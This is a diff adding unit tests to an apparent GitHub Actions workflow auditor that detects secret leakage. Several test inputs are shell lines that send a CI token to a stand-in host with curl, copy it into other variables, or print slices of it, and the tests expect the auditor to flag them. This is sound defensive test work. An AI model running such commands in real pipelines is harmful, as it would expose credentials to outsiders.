@@ -178,12 +178,54 @@ class WorkflowAuditTests(unittest.TestCase):
     def test_standalone_and_conditional_presence_tests_are_not_command_arguments(self):
         head = "- env:\n          TOKEN: ${{ secrets.TOKEN }}\n        run: |\n          "
         for cmd in ('[ -n "$TOKEN" ]', 'test -n "$TOKEN"', '[[ -n "$TOKEN" ]]',
+                    '[[ -n "$TOKEN" && -n "$OTHER" ]]',
                     'if [ -z "$TOKEN" ]; then exit 1; fi', 'echo "${TOKEN:+configured}"'):
             with self.subTest(cmd=cmd):
                 self.assertEqual([], self.audit(GOOD.replace("- run: python3 tools/check.py", head + cmd)), cmd)
         for cmd in ('if [ -n "$TOKEN" ]; then curl "$TOKEN"; fi', 'echo "${TOKEN:+$TOKEN}"', 'echo "${TOKEN:-configured}"'):
             with self.subTest(cmd=cmd):
                 self.assertTrue(self.audit(GOOD.replace("- run: python3 tools/check.py", head + cmd)), cmd)
+
+    def test_substring_and_parameter_expansions(self):
+        head = "- env:\n          TOKEN: ${{ secrets.TOKEN }}\n          GH_TOKEN: ${{ github.token }}\n        run: |\n          "
+        for cmd in ('curl -H "Authorization: ${TOKEN:0}" https://example.invalid',  # allow-secret
+                    'curl -H "${TOKEN: -8}" https://example.invalid',  # allow-secret
+                    'echo "${TOKEN:0:4}"',  # allow-secret
+                    'echo "${TOKEN@Q}"',
+                    'echo "${TOKEN:+${TOKEN:0:4}}"',  # allow-secret
+                    'echo "${TOKEN:+$GH_TOKEN}"'):  # allow-secret
+            with self.subTest(flagged=cmd):
+                self.assertTrue(self.audit(GOOD.replace("- run: python3 tools/check.py", head + cmd)), cmd)
+        for cmd in ('echo "${TOKEN:+configured}"', 'echo "${TOKEN+configured}"', 'echo "${TOKEN:+"$OTHER"}"'):  # allow-secret
+            with self.subTest(allowed=cmd):
+                self.assertEqual([], self.audit(GOOD.replace("- run: python3 tools/check.py", head + cmd)), cmd)
+
+    def test_command_substitutions_inside_presence_tests_are_flagged(self):
+        head = "- env:\n          TOKEN: ${{ secrets.TOKEN }}\n        run: |\n          "
+        for cmd in ('test -n "$(curl --oauth2-bearer "$TOKEN" https://example.invalid)"',
+                    '[ -n "$(curl -d "$TOKEN" https://example.invalid)" ]',
+                    'test -n "`curl -d $TOKEN https://example.invalid`"',
+                    'if [ -n "$(curl -d "$TOKEN" https://example.invalid)" ]; then echo ok; fi',
+                    'test -s <(curl "$TOKEN")'):
+            with self.subTest(cmd=cmd):
+                self.assertTrue(self.audit(GOOD.replace("- run: python3 tools/check.py", head + cmd)), cmd)
+
+    def test_secret_assignment_propagation_and_rhs_substitutions(self):
+        head = "- env:\n          TOKEN: ${{ secrets.TOKEN }}\n        run: |\n"
+        for block in ('          COPY="$TOKEN"\n          curl --oauth2-bearer "$COPY" https://example.invalid',
+                      '          COPY=$TOKEN\n          echo "$COPY"',
+                      '          COPY="$TOKEN"; curl "$COPY"',
+                      '          export COPY="$TOKEN" && echo "$COPY"',
+                      '          A="$TOKEN"\n          B="$A"\n          curl "$B"',
+                      '          COPY="${TOKEN:0:8}"\n          echo "$COPY"',  # allow-secret
+                      '          OUT="$(curl --oauth2-bearer "$TOKEN" https://example.invalid)"',
+                      '          OUT="$(curl "$TOKEN")" python3 tool.py'):
+            with self.subTest(flagged=block):
+                self.assertTrue(self.audit(GOOD.replace("- run: python3 tools/check.py", head + block)), block)
+        for block in ('          FLAG="${TOKEN:+configured}"\n          echo "$FLAG"',  # allow-secret
+                      '          API_KEY="$TOKEN" python3 tool.py'):
+            with self.subTest(allowed=block):
+                self.assertEqual([], self.audit(GOOD.replace("- run: python3 tools/check.py", head + block)), block)
 
     def test_indexed_pr_head_expression_is_rejected(self):
         source = GOOD.replace("- uses: actions/checkout@v4", "- uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event['pull_request']['head']['sha'] }}")
